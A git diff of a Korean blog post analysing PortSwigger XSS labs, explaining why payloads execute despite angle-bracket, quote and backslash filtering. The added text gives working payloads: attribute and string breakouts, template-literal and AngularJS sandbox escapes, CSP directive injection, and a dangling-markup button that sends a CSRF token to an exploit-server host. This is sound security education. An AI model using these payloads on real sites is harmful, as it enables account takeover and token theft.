@@ -1,8 +1,8 @@
 +++
 date = '2026-06-10T14:00:00+09:00'
 draft = false
-title = '[Lab] PortSwigger - Cross-Site Scripting(XSS) 토픽 정리 및 실습'
-summary = "XSS의 정의와 동작 원리, Reflected·Stored·DOM 기반 세 가지 유형, 공격이 초래하는 영향과 진단 방법, 그리고 CSP를 포함한 대응 방안을 정리한 자료"
+title = '[Lab] PortSwigger - 꺾쇠를 막았는데 왜 XSS가 실행될까?'
+summary = "PortSwigger XSS 30문제에서 서버가 막은 문자와 실제로 실행된 입력을 비교하고, 입력이 나온 위치마다 무엇을 확인해야 하는지 정리"
 toc = true
 tags = ["XSS", "PortSwigger", "CSP"]
 aliases = ['/note/note-portswigger---cross-site-scriptingxss-토픽-정리/']
@@ -12,207 +12,247 @@ aliases = ['/note/note-portswigger---cross-site-scriptingxss-토픽-정리/']
 
 ## 들어가며
 
-Cross-Site Scripting(XSS)은 웹 애플리케이션에서 가장 흔하게 발견되는 취약점 중 하나다.  
-공격자가 취약한 사이트를 통해 악성 스크립트를 다른 사용자의 브라우저에서 실행시키는 기법으로, 이름과 달리 대상은 서버가 아니라 애플리케이션을 이용하는 **다른 사용자**다.
+XSS를 진단할 때 나는 입력한 값이 화면에 나오는 곳을 찾으면 항상 `'"<>` 같은 문자를 먼저 넣어 본다.  
+이때 응답에서 `<`와 `>`가 `&lt;`와 `&gt;`로 바뀌어 있으면, 태그를 넣을 수 없으니 막힌 곳처럼 보인다.
 
-이 글에서는 XSS의 기본 정의와 동작 원리, 세 가지 주요 유형, 공격이 초래하는 영향, 그리고 진단과 대응 방법을 정리한다.  
-유형별 Lab 풀이는 별도의 Write-up으로 정리했으며, 본문 마지막에서 연결한다.
+그런데 PortSwigger의 [XSS 문제 30개](/write-up/portswigger/xss/)를 풀다 보면 서버가 꺾쇠를 막아 둔 문제가 일곱 개 나오고, 일곱 문제 모두 `alert()`가 실행된다.
 
-![image.png](images/image.png)
-*https://portswigger.net/web-security*
+> 분명히 문자를 막았는데 왜 실행됐을까?
 
 ---
 
-## XSS란?
+## 꺾쇠를 막은 일곱 문제
 
-XSS는 공격자가 사용자와 애플리케이션 사이의 상호작용을 침해할 수 있는 웹 보안 취약점이다.  
-서로 다른 웹사이트를 격리하도록 설계된 동일 출처 정책(Same-Origin Policy)을 우회하게 만들어, 공격자가 피해자 사용자로 위장하도록 허용한다.
+각 문제에서 입력이 들어간 곳과 서버가 막은 문자, 실제로 실행된 입력을 나란히 놓으면 다음과 같다.
 
-이를 통해 공격자는 해당 사용자가 수행할 수 있는 모든 행위를 대신 수행하고, 사용자가 접근할 수 있는 모든 데이터를 열람할 수 있다.  
-만약 피해자가 애플리케이션 내에서 관리자 같은 높은 권한을 가진 사용자라면, 공격자는 애플리케이션의 전체 기능과 데이터에 대한 통제권까지 확보할 수 있다.
+| 입력이 들어간 곳 | 막은 문자 | 실행된 입력 |
+| --- | --- | --- |
+| [`<input>`의 `value` 속성](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-attribute-with-angle-brackets-html-encoded/) | `<>` | `x" autofocus onfocus="alert(1)` |
+| [`<link>`의 `href` 속성](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-in-canonical-link-tag/) | `<>` | `'accesskey='x'onclick='alert(1)` |
+| [JavaScript 문자열](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-a-javascript-string-with-angle-brackets-html-encoded/) | `<>` | `';alert(1);var foo='` |
+| [JavaScript 문자열](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-a-javascript-string-with-angle-brackets-and-double-quotes-html-encoded-and-single-quotes-escaped/) | `<>"'` | `\';alert(1);//` |
+| [`onclick` 안의 JavaScript 문자열](/write-up/portswigger/xss/write-up-portswigger---stored-xss-into-onclick-event-with-angle-brackets-and-double-quotes-html-encoded-and-single-quotes-and-backslash-escaped/) | `<>"'\` | `http:&#39;);alert(&#39;1` |
+| [템플릿 리터럴](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-a-template-literal-with-angle-brackets-single-double-quotes-backslash-and-backticks-unicode-escaped/) | `` <>"'\` `` | `${alert(1)}` |
+| [AngularJS가 처리하는 본문](/write-up/portswigger/xss/write-up-portswigger---dom-xss-in-angularjs-expression-with-angle-brackets-and-double-quotes-html-encoded/) | `<>"` | `{{$on.constructor('alert(1)')()}}` |
 
----
+실행된 입력 일곱 개에는 꺾쇠가 하나도 없다.
 
-## XSS는 어떻게 동작하는가
-
-XSS는 취약한 웹사이트를 조작해, 사용자에게 악성 JavaScript가 반환되도록 만드는 방식으로 동작한다.  
-이 악성 코드가 피해자의 브라우저 안에서 실행되는 순간, 공격자는 그 사용자가 애플리케이션과 맺고 있는 상호작용을 완전히 장악할 수 있게 된다.
-
-즉 XSS의 핵심은 "신뢰할 수 없는 입력이 필터링·인코딩 없이 출력에 삽입되어, 데이터가 아니라 실행 가능한 코드로 해석되는 것"에 있다.
-
-> XSS 취약점을 증명(PoC)할 때는 브라우저에서 임의의 JavaScript가 실제로 실행되는지를 확인한다. 전통적으로 짧고 무해하며 성공 여부를 놓치기 어려운 `alert()` 함수를 사용해 왔다. 다만 Chrome 92(2021년 7월) 이후로는 교차 출처 iframe에서 `alert()` 호출이 차단되므로, 이런 상황에서는 `print()` 함수를 대체 PoC로 사용한다.
-
----
-
-## XSS의 유형
-
-XSS는 악성 스크립트가 어디에서 유입되는지에 따라 크게 세 가지로 나뉜다.
-
-| 유형          | 스크립트 출처                       | 특징                                          |
-| ------------- | ----------------------------------- | --------------------------------------------- |
-| Reflected XSS | 현재 HTTP 요청                      | 요청에 담긴 입력이 즉시 응답에 반사됨          |
-| Stored XSS    | 웹사이트의 데이터베이스             | 저장된 입력이 이후 응답에서 실행됨             |
-| DOM-Based XSS | 클라이언트 측 코드(JavaScript)      | 서버가 아닌 브라우저의 DOM 처리 과정에서 발생  |
-
-### Reflected XSS
-
-Reflected XSS는 가장 단순한 형태의 XSS다.  
-애플리케이션이 HTTP 요청으로 받은 데이터를 안전하지 않은 방식으로 **즉시 응답에 포함**시킬 때 발생한다.
-
-예를 들어 다음과 같이 요청 파라미터가 그대로 응답에 출력되는 경우를 보자.
+꺾쇠는 태그를 새로 만들 때 필요한 문자다. 아무것도 막지 않은 [검색](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-html-context-with-nothing-encoded/)과 [댓글](/write-up/portswigger/xss/write-up-portswigger---stored-xss-into-html-context-with-nothing-encoded/) 문제에서는 입력이 `<h1>`이나 `<p>` 태그 사이에 들어가서, 코드를 실행하려면 `<script>` 태그를 새로 만들어야 했다.  
+하지만 표의 위쪽 세 문제에서는 입력이 이미 태그의 속성이나 스크립트 안에 들어가 있다. 여기서는 값을 감싼 따옴표만 닫으면 그 뒤에 쓴 내용이 속성이나 코드가 된다.
 
 ```html
-https://insecure-website.com/status?message=All+is+well.
-
-<p>Status: All is well.</p>
+<input type="text" name="search" value="x" autofocus onfocus="alert(1)">
 ```
-
-애플리케이션이 이 데이터를 별도로 처리하지 않으므로, 공격자는 파라미터 자리에 스크립트를 넣어 다음과 같은 공격을 구성할 수 있다.
-
-```html
-https://insecure-website.com/status?message=<script>/* Bad stuff here... */</script>
-
-<p>Status: <script>/* Bad stuff here... */</script></p>
-```
-
-피해자가 공격자가 만든 URL에 접속하면, 스크립트가 해당 사용자의 세션 컨텍스트에서 실행된다.
-
-### Stored XSS
-
-Stored XSS(Persistent XSS 또는 Second-Order XSS)는 애플리케이션이 신뢰할 수 없는 출처의 데이터를 받아 **저장**했다가, 이후 응답에서 안전하지 않은 방식으로 출력할 때 발생한다.
-
-이 데이터는 블로그 댓글, 채팅방 닉네임, 주문서의 연락처처럼 사용자가 직접 제출하는 값일 수도 있고, 웹메일이 표시하는 SMTP 메시지나 모니터링 도구가 표시하는 패킷 데이터처럼 다른 경로에서 유입되는 값일 수도 있다.
-
-예를 들어 사용자들이 남긴 메시지를 다른 사용자에게 보여 주는 게시판이 있다고 하자.
-
-```html
-<p>Hello, this is my message!</p>
-```
-
-애플리케이션이 입력을 별도로 처리하지 않으면, 공격자는 다른 사용자를 겨냥한 스크립트가 담긴 메시지를 저장할 수 있다.
-
-```html
-<p><script>/* Bad stuff here... */</script></p>
-```
-
-이후 그 게시글을 조회하는 모든 사용자의 브라우저에서 스크립트가 실행된다는 점이 Reflected XSS와의 결정적 차이다.
-
-### DOM-Based XSS
-
-DOM-Based XSS(DOM XSS)는 클라이언트 측 JavaScript가 신뢰할 수 없는 출처의 데이터를 안전하지 않게 처리할 때, 특히 그 데이터를 DOM에 다시 써 넣을 때 발생한다.  
-서버 측 코드가 아니라 브라우저에서 실행되는 코드 자체에 취약점이 존재한다는 점이 앞의 두 유형과 다르다.
-
-예를 들어 입력 필드의 값을 읽어 HTML 요소에 그대로 써 넣는 코드를 보자.
 
 ```javascript
-var search = document.getElementById('search').value;
-var results = document.getElementById('results');
-results.innerHTML = 'You searched for: ' + search;
+var searchTerms = '';alert(1);var foo='';
 ```
 
-공격자가 입력 필드의 값을 제어할 수 있다면, 자신의 스크립트가 실행되도록 만드는 값을 구성할 수 있다.
+즉, 이 세 곳에서 필요한 문자는 따옴표였고 따옴표는 막혀 있지 않았다.  
+그렇다면 따옴표까지 막으면 되지 않을까?
+
+---
+
+## 따옴표 앞에 역슬래시 붙이기
+
+JavaScript 문자열 안에서 따옴표를 막을 때는 보통 앞에 역슬래시를 붙인다. `\'`는 문자열을 끝내지 않고 따옴표 글자 하나로 처리되기 때문이다.  
+표의 [네 번째 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-a-javascript-string-with-angle-brackets-and-double-quotes-html-encoded-and-single-quotes-escaped/)도 이 방식으로 `'`를 `\'`로 바꾼다. 그런데 역슬래시를 직접 입력하면 그대로 남는다.
+
+```text
+입력한 값
+\';alert(1);//
+
+서버를 거친 값
+\\';alert(1);//
+```
+
+서버가 붙인 역슬래시와 입력한 역슬래시가 만나 `\\`가 되었다. JavaScript는 이를 역슬래시 글자 하나로 읽고, 바로 뒤의 `'`에서 문자열을 끝낸다.
+
+[검색 결과를 JSON으로 받는 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-dom-xss/)도 같은 방법으로 풀린다. 서버는 `"`를 `\"`로 바꾸지만 역슬래시는 그대로 두고, 페이지의 스크립트는 이 JSON을 `eval()`로 실행한다. 여기서는 `\"-alert(1)}//`를 넣어 문자열을 닫는다.
+
+그러면 역슬래시까지 처리하면 어떻게 될까? [따옴표와 역슬래시를 모두 이스케이프하는 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-a-javascript-string-with-single-quote-and-backslash-escaped/)에서는 문자열을 닫을 수 없다. 대신 이 문제는 꺾쇠를 막지 않아서, 다음 입력이 실행된다.
 
 ```html
-You searched for: <img src=1 onerror='/* Bad stuff here... */'>
+<script>
+    var searchTerms = '</script><script>alert(1)</script><script>';
+</script>
 ```
 
-일반적으로 이 입력 필드는 URL 쿼리 문자열 같은 HTTP 요청의 일부에서 채워지므로, 공격자는 Reflected XSS와 마찬가지로 악성 URL을 통해 공격을 전달할 수 있다.
+JavaScript로만 보면 `</script>`는 따옴표로 감싼 글자일 뿐이다.  
+하지만 브라우저는 JavaScript를 실행하기 전에 HTML부터 파싱해 `<script>`가 어디서 끝나는지 정한다. [HTML Standard - Script data state](https://html.spec.whatwg.org/multipage/parsing.html#script-data-state) 규칙에는 따옴표를 확인하는 단계가 없으므로, 문자열 안에 있는 `</script>`에서도 스크립트가 끝난다. 그 뒤의 `<script>alert(1)</script>`는 새로운 스크립트로 실행된다.
+
+앞의 두 문제는 역슬래시를 빠뜨렸고, 이 문제는 꺾쇠를 빠뜨렸다. 그렇다면 따옴표와 역슬래시, 꺾쇠를 하나도 빠뜨리지 않고 막으면 안전할까?
 
 ---
 
-## XSS로 할 수 있는 것
+## 같은 필터, 다른 위치
 
-XSS 취약점을 익스플로잇한 공격자는 일반적으로 다음과 같은 행위를 수행할 수 있다.
+PortSwigger의 문제는 막는 문자와 입력 위치가 함께 바뀐다. 무엇이 결과를 가르는지 보기 위해 필터는 하나로 고정하고 위치만 바꾸었다.
 
-- 피해자 사용자로 위장하거나 가장
-- 해당 사용자가 수행할 수 있는 모든 행위 수행
-- 사용자가 접근 가능한 모든 데이터 열람
-- 사용자의 로그인 자격 증명 탈취
-- 웹사이트 변조(Defacement)
-- 웹사이트에 트로이목마 기능 삽입
+```javascript
+const filter = s => s
+  .replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;')
+  .replace(/\\/g, '\\\\').replace(/'/g, "\\'").replace(/`/g, '\\`');
+```
 
----
+지금까지 나온 문자를 모두 처리하는 필터다. 이 필터를 거친 값을 `<script>` 안의 문자열, `onclick` 안의 문자열, `<script>` 안의 템플릿 리터럴에 각각 넣은 결과는 다음과 같다.
 
-## XSS의 영향
+| 넣은 값 | `var q = '…';` | `onclick="track('…')"` | ``var q = `…`;`` |
+| --- | --- | --- | --- |
+| `'-alert(1)-'` | 막힘 | 막힘 | 막힘 |
+| `\'-alert(1)//` | 막힘 | 막힘 | 막힘 |
+| `</script><script>alert(1)</script>` | 막힘 | 막힘 | 막힘 |
+| `&#39;-alert(1)-&#39;` | 막힘 | **실행** | 막힘 |
+| `${alert(1)}` | 막힘 | 막힘 | **실행** |
 
-XSS의 실제 영향은 애플리케이션의 성격과 데이터 민감도, 그리고 침해된 사용자의 권한 수준에 따라 크게 달라진다.
+*같은 필터를 거친 값을 Chrome 156에서 실행한 결과 (`onclick`은 링크를 누른 결과)*
 
-- **정적 안내형(Brochureware) 애플리케이션**: 모든 사용자가 익명이고 정보가 공개되어 있다면 영향은 대체로 미미하다.
-- **민감 데이터를 다루는 애플리케이션**: 금융 거래, 이메일, 의료 기록 등을 다룬다면 영향은 대체로 심각하다.
-- **높은 권한을 가진 사용자가 침해된 경우**: 공격자가 애플리케이션 전체를 장악하고 모든 사용자와 데이터를 침해할 수 있어 영향은 치명적이다.
+첫 번째 위치에서는 다섯 개가 모두 막혔다. 그런데 나머지 두 위치에서는 서로 다른 값이 하나씩 실행된다.
 
----
+`onclick`의 코드는 JavaScript이면서 HTML 속성 값이다. 서버가 검사할 때 `&#39;`에는 따옴표가 없지만, 브라우저는 속성 값을 읽으면서 `&#39;`를 `'`로 바꾼 다음 JavaScript로 실행한다. `<script>` 안에서는 [엔티티를 해석하지 않으므로](/analysis/analysis-브라우저의-인코딩-해석-규칙-분석/) 같은 값이 실행되지 않는다.  
+필터에서 `&`까지 `&amp;`로 바꾸면 이 값은 막힌다. 하지만 템플릿 리터럴의 `${alert(1)}`은 그 뒤에도 그대로 실행된다.
 
-## XSS 진단 방법
+템플릿 리터럴은 `${}` 안을 식으로 계산해서 결과를 문자열에 넣는다. 문자열을 닫지 않아도 코드가 실행되므로, 문자열을 닫는 문자를 아무리 막아도 영향이 없다.
 
-대부분의 XSS 취약점은 Burp Suite의 웹 취약점 스캐너로 빠르고 안정적으로 탐지할 수 있다. 수동 진단의 접근은 유형에 따라 다르다.
+링크 주소에서도 비슷한 일이 생긴다. [작성자 링크의 `href`](/write-up/portswigger/xss/write-up-portswigger---stored-xss-into-anchor-href-attribute-with-double-quotes-html-encoded/)나 [Back 링크의 `href`](/write-up/portswigger/xss/write-up-portswigger---dom-xss-in-jquery-anchor-href-attribute-sink-using-location.search-source/)처럼 주소 전체를 입력할 수 있으면 `javascript:alert(1)`을 넣는 것으로 충분하다.  
+[`javascript:` 주소 안의 문자열에 입력이 들어가는 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-in-a-javascript-url-with-some-characters-blocked/)에서는 `%27`이 `&#39;`와 같은 역할을 한다. 응답에는 `%27`로 남아 있지만 링크를 누르면 `'`로 디코딩된 뒤 실행된다. 이 문제는 소괄호와 공백까지 막지만, `onerror`에 `alert`를 넣고 `throw`로 오류를 일으키면 괄호 없이도 `alert`가 호출된다.
 
-Reflected·Stored XSS의 수동 진단은, 애플리케이션의 모든 입력 지점에 짧은 고유 문자열(예: 임의의 영숫자 조합)을 넣고, 그 값이 HTTP 응답에서 어느 위치에 반환되는지 확인한 뒤, 각 위치에서 적절히 조작한 입력으로 임의의 JavaScript를 실행시킬 수 있는지 개별적으로 검증하는 과정이다. 이를 통해 XSS가 발생하는 **컨텍스트**를 파악하고, 그에 맞는 페이로드를 선택한다.
-
-URL 파라미터에서 비롯되는 DOM-Based XSS도 유사하다. 파라미터에 고유 입력을 넣고 브라우저 개발자 도구로 DOM에서 그 입력을 검색한 뒤, 각 위치가 익스플로잇 가능한지 확인한다.  
-다만 `document.cookie` 같은 비(非) URL 기반 입력이나 `setTimeout` 같은 비 HTML 기반 싱크(sink)에서 발생하는 DOM XSS는 탐지가 훨씬 어려워, JavaScript 코드를 직접 검토하는 것 외에는 대안이 없는 경우가 많다.
-
----
-
-## 관련 주제
-
-### Content Security Policy(CSP)
-
-CSP는 XSS를 비롯한 일부 취약점의 영향을 완화하기 위한 브라우저 메커니즘이다.  
-CSP를 적용한 애플리케이션에 XSS 유사 동작이 존재하더라도 CSP가 익스플로잇을 방해하거나 차단할 수 있다. 다만 CSP 자체를 우회해 기저의 취약점을 익스플로잇할 수 있는 경우도 많다.
-
-### Dangling Markup Injection
-
-입력 필터나 방어 기제 때문에 완전한 XSS 익스플로잇이 불가능한 상황에서, 교차 도메인으로 데이터를 탈취하기 위해 사용하는 기법이다.  
-다른 사용자에게 노출되는 민감 정보를 캡처하는 데 자주 활용되며, 여기에는 사용자를 대신해 비인가 행위를 수행하는 데 쓰일 수 있는 CSRF 토큰도 포함된다.
+결국 서버가 같은 문자를 막아도, 브라우저가 그 위치의 값을 어떤 규칙으로 읽는지에 따라 결과가 달라진다.
 
 ---
 
-## 대응 방안
+## `{{1+1}}`을 검색하면 2가 나온다
 
-XSS 방어는 단순한 경우도 있지만, 애플리케이션의 복잡도와 사용자 입력 처리 방식에 따라 훨씬 까다로워질 수 있다. 일반적으로는 다음 조치들을 조합해 대응한다.
+그런데 처음 표의 마지막 문제는 브라우저의 규칙만으로 설명되지 않는다.  
+이 문제에서 `{{1+1}}`을 검색하면 검색어 자리에 `2`가 나온다.
 
-- **입력값 도착 시 필터링**: 입력을 받는 시점에 예상되거나 유효한 형태를 기준으로 가능한 한 엄격하게 필터링한다.
-- **출력 시 인코딩**: 사용자가 제어 가능한 데이터를 응답에 출력하는 시점에, 그 데이터가 실행 가능한 콘텐츠로 해석되지 않도록 인코딩한다. 출력 컨텍스트에 따라 HTML·URL·JavaScript·CSS 인코딩을 조합해야 한다.
-- **적절한 응답 헤더 사용**: HTML이나 JavaScript를 담을 의도가 없는 응답에는 `Content-Type`과 `X-Content-Type-Options` 헤더를 사용해 브라우저가 응답을 의도한 대로 해석하게 한다.
-- **Content Security Policy**: 마지막 방어선으로 CSP를 적용해, 그럼에도 남아 있는 XSS의 심각도를 낮춘다.
+![{{1+1}}을 검색하자 검색 결과에 2가 표시된 화면](images/angularjs-2.png)
 
-핵심은 **출력 인코딩**이 컨텍스트에 좌우된다는 점이다. 같은 값이라도 HTML 본문, 속성 값, `<script>` 블록 내부, URL 파라미터 중 어디에 출력되는지에 따라 필요한 인코딩이 달라진다.
+*그림 1. [AngularJS 문제](/write-up/portswigger/xss/write-up-portswigger---dom-xss-in-angularjs-expression-with-angle-brackets-and-double-quotes-html-encoded/)에서 `{{1+1}}`을 검색한 결과*
+
+`{{ }}`는 HTML 문법도 JavaScript 문법도 아니다. 이 페이지는 AngularJS를 불러오고, AngularJS는 `ng-app`이 붙은 요소 안에서 `{{ }}`를 찾아 그 안의 식을 계산한다. 브라우저가 해석을 마친 화면을 라이브러리가 한 번 더 해석하는 것이다.
+
+이 식은 [`window`가 아닌 scope 객체를 기준으로 계산](https://docs.angularjs.org/guide/expression)되므로 `{{alert(1)}}`은 바로 실행되지 않는다. 그래서 scope에 있는 함수 `$on`의 `constructor`, 즉 문자열을 함수로 만드는 `Function`을 꺼내 쓴다.
+
+```javascript
+{{$on.constructor('alert(1)')()}}
+```
+
+나는 30문제 중 AngularJS를 이용하는 expert 문제에서 막혔다. 앞의 문제들은 브라우저가 입력을 어떻게 처리하는지 알면 풀 수 있었지만, 여기서는 그 위에서 동작하는 프레임워크를 새로 배워야 했다.  
+AngularJS 1.6 이전 버전에는 식이 `Function` 같은 위험한 객체에 접근하지 못하게 검사하는 샌드박스가 있다. [따옴표까지 쓸 수 없는 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-with-angularjs-sandbox-escape-without-strings/)에서 사용한 입력은 다음과 같다.
+
+```javascript
+toString().constructor.prototype.charAt=[].join;
+[1]|orderBy:toString().constructor.fromCharCode(120,61,97,108,101,114,116,40,49,41)=1
+```
+
+첫 줄은 샌드박스가 검사할 때 사용하는 문자열 함수 `charAt`을 다른 함수로 바꿔 검사가 제대로 되지 않게 한다. 둘째 줄은 따옴표 없이 문자 코드로 `x=alert(1)`을 만들고, 이를 식으로 계산하는 `orderBy`에 넘긴다.
+
+AngularJS는 1.6에서 샌드박스를 없앴다. [AngularJS 보안 가이드](https://docs.angularjs.org/guide/security)는 식을 제어할 수 있으면 샌드박스가 있어도 항상 JavaScript 실행까지 이를 수 있었다고 설명하고, 사용자가 템플릿을 바꿀 수 없게 만들라고 한다. 여기서도 막아야 했던 것은 입력이 `ng-app` 안에 들어가는 일이었다.
 
 ---
 
-## 실습
+## 태그는 들어갔는데 실행되지 않을 때
 
-PortSwigger Web Security Academy의 XSS 랩을 유형별로 풀어 정리했다.
-각 랩의 상세 풀이는 Write-up으로 별도 정리했으며, 아래는 유형별 개요다.
+지금까지는 입력이 코드로 해석되면 대부분 바로 실행됐다. 그런데 [검색어를 `innerHTML`로 넣는 문제](/write-up/portswigger/xss/write-up-portswigger---dom-xss-in-innerhtml-sink-using-source-location.search/)에서는 `<script>alert(1)</script>`가 태그로 들어가도 아무 일이 일어나지 않는다. `innerHTML`로 넣은 `<script>`는 실행되지 않기 때문이다([InnerHTML과 Script 태그 분석](/analysis/analysis-innerhtml과-script-태그-분석/)).  
+이때는 `<img src=x onerror="alert(1)">`처럼 스스로 이벤트를 일으키는 태그를 넣는다. 이미지를 불러오지 못하면 `onerror`가 실행된다.
 
-| 유형                         | 대표 Lab                                                    | 난이도                    |
-| ---------------------------- | ----------------------------------------------------------- | ------------------------- |
-| 기본 Reflected·Stored XSS    | HTML context with nothing encoded                           | APPRENTICE                |
-| DOM-Based XSS                | document.write / innerHTML / jQuery sink                     | APPRENTICE · PRACTITIONER |
-| HTML·JavaScript 컨텍스트     | attribute / JavaScript string / template literal            | APPRENTICE · PRACTITIONER |
-| 태그·속성 필터 우회          | most tags blocked / SVG markup allowed                      | PRACTITIONER              |
-| 공격 영향 확장               | stealing cookies / capturing passwords / bypassing CSRF     | PRACTITIONER              |
-| AngularJS 샌드박스 탈출      | sandbox escape without strings / sandbox escape with CSP    | EXPERT                    |
-| CSP·Dangling Markup 우회     | strict CSP with dangling markup / CSP policy injection      | PRACTITIONER · EXPERT     |
+[댓글을 `innerHTML`로 넣는 문제](/write-up/portswigger/xss/write-up-portswigger---stored-dom-xss/)도 마지막에는 같은 태그를 쓴다. 이 문제는 `replace('<', '&lt;')`로 꺾쇠를 막지만, 문자열을 넘긴 `replace()`는 처음 나온 하나만 바꾼다. 그래서 `<<img onerror=alert(1) src='>'>`처럼 앞에 꺾쇠를 하나 더 붙이면 뒤의 태그가 남는다.
 
-전체 풀이는 [XSS Write-up 아카이브](/write-up/portswigger/xss/)에서 확인할 수 있다.
+[태그와 이벤트 이름을 막는 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-html-context-with-most-tags-and-attributes-blocked/)에서는 이벤트가 일어날 상황까지 만들어야 했다. Burp Intruder로 이름을 하나씩 넣어 보면 `<body>` 태그와 `onresize` 이벤트가 통과하지만, `<body onresize=print()>`는 창 크기가 바뀌어야 실행된다. 그래서 이 페이지를 iframe으로 열고, 로드가 끝나면 iframe의 너비를 바꾼다.
+
+```html
+<iframe
+  src="https://<lab-id>.web-security-academy.net/?search=%22%3E%3Cbody%20onresize=print()%3E"
+  onload="this.style.width='100px'">
+</iframe>
+```
+
+다른 문제에서도 필터를 통과한 입력마다 실행되는 시점이 다르다.
+
+| 통과한 입력 | 코드가 실행되는 시점 |
+| --- | --- |
+| [`<xss id=x onfocus=… tabindex=1>`](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-into-html-context-with-all-tags-blocked-except-custom-ones/) | 주소 끝의 `#x`로 요소에 포커스가 갈 때 |
+| [`<svg><animateTransform onbegin=…>`](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-with-some-svg-markup-allowed/) | 페이지가 열리고 애니메이션이 시작될 때 |
+| [`#<img src=x onerror=print()>`](/write-up/portswigger/xss/write-up-portswigger---dom-xss-in-jquery-selector-sink-using-a-hashchange-event/) | iframe으로 연 뒤 `#` 뒤쪽을 바꿔 `hashchange`가 일어날 때 |
+| [`<link … accesskey='x' onclick=…>`](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-in-canonical-link-tag/) | 사용자가 단축키를 누를 때 |
+| [`<a><animate attributeName="href" values="javascript:…">`](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-with-event-handlers-and-href-attributes-blocked/) | 사용자가 링크를 누를 때 |
+
+마지막 문제는 모든 이벤트 핸들러와 `href` 속성을 막는다. 하지만 `<animate>`는 `attributeName`에 적은 속성을 나중에 바꾸는 태그라서, `href`가 속성 이름 대신 값으로 들어가 필터를 지나간다.
+
+아래쪽 두 문제는 피해자가 직접 눌러야 실행되고, 나머지는 페이지를 여는 것만으로 실행된다. 같은 XSS라도 실제 위험도를 정할 때 차이가 나는 부분이다.
+
+---
+
+## CSP가 실행을 막고 있다면
+
+필터를 지나고 이벤트까지 일으켜도 CSP가 실행을 막을 수 있다. [CSP가 적용된 검색 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-protected-by-csp-with-csp-bypass/)에서 `<script>alert(1)</script>`는 응답에 그대로 들어가지만, `script-src 'self'` 때문에 실행되지 않는다.
+
+이 문제의 응답 헤더에는 입력이 들어가는 곳이 하나 더 있다. `token` 파라미터의 값이 `report-uri` 뒤에 붙는다.
+
+```http
+Content-Security-Policy: default-src 'self'; object-src 'none'; script-src 'self'; style-src 'self'; report-uri /csp-report?token=xss
+```
+
+CSP는 세미콜론으로 지시어를 나눈다. 따라서 `token`에 `;script-src-elem 'unsafe-inline'`을 넣으면 정책에 새로운 지시어가 생기고, `<script>` 태그에는 `script-src`보다 [`script-src-elem`](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy/script-src-elem)이 먼저 적용되어 막혔던 스크립트가 실행된다. 속성에서 따옴표로 값을 닫던 것과 같은 일을 헤더에서는 세미콜론이 한다.
+
+정책을 바꿀 수 없을 때도 이미 허용된 코드가 입력을 읽는다면 실행될 수 있다. [AngularJS와 CSP가 함께 있는 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-with-angularjs-sandbox-escape-and-csp/)의 `ng-focus`는 브라우저의 이벤트 속성이 아니라 AngularJS가 읽는 속성이다. 허용된 파일인 AngularJS가 식을 대신 계산하므로 CSP의 인라인 스크립트 제한에 걸리지 않는다.
+
+그렇다면 스크립트를 전혀 실행할 수 없는 곳은 안전할까?  
+지금까지는 `alert()`나 `print()`가 실행되면 풀리는 문제였지만, 실제 공격에서는 실행된 스크립트로 [세션 쿠키](/write-up/portswigger/xss/write-up-portswigger---exploiting-cross-site-scripting-to-steal-cookies/)나 [자동 완성된 비밀번호](/write-up/portswigger/xss/write-up-portswigger---exploiting-cross-site-scripting-to-capture-passwords/)를 읽고, [CSRF 토큰](/write-up/portswigger/xss/write-up-portswigger---exploiting-xss-to-bypass-csrf-defenses/)을 읽어 피해자의 이메일을 바꿀 수도 있다. 그런데 [CSP가 더 엄격한 문제](/write-up/portswigger/xss/write-up-portswigger---reflected-xss-protected-by-very-strict-csp-with-dangling-markup-attack/)에서는 이 CSRF 토큰을 스크립트 없이 얻는다.
+
+```html
+hacker@evil-user.net"><button
+  formaction="https://<exploit-id>.exploit-server.net/exploit"
+  formmethod="get">Click</button>
+```
+
+CSRF 토큰이 든 폼 안에 버튼을 하나 넣으면, 사용자가 버튼을 누를 때 토큰이 함께 공격자의 서버로 전송된다. 폼을 보낼 주소는 `form-action` 지시어가 제한하는데 이 정책에는 빠져 있고, [`default-src`를 적어도 `form-action`에는 적용되지 않는다](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy/form-action).
+
+---
+
+## 진단할 때 무엇부터 넣어 볼까
+
+처음에 말한 `'"<>`으로 돌아가 보자. 이 네 문자만 넣고 응답을 보면 앞의 문제 중 여럿을 놓친다.
+
+- `\`를 처리하는지 알 수 없다. 따옴표가 `\'`로 바뀐 것만 보고 지나가게 된다.
+- `${}`, `{{}}`, `&#39;`, `javascript:`은 네 문자가 모두 막힌 위치에서도 실행될 수 있다.
+- `document.write()`를 쓰는 [추적 이미지](/write-up/portswigger/xss/write-up-portswigger---dom-xss-in-document.write-sink-using-source-location.search/)와 [재고 확인](/write-up/portswigger/xss/write-up-portswigger---dom-xss-in-document.write-sink-using-source-location.search-inside-a-select-element/) 문제처럼 브라우저의 스크립트가 주소에서 값을 읽어 넣으면, 태그는 응답 원문이 아니라 개발자 도구의 Elements에서 확인된다. 주소의 `#` 뒤에 넣은 값은 서버로 전송되지도 않는다.
+
+그렇다고 문자를 한꺼번에 많이 넣으면, 필터에 걸렸을 때 어느 문자 때문인지 알기 어렵다.  
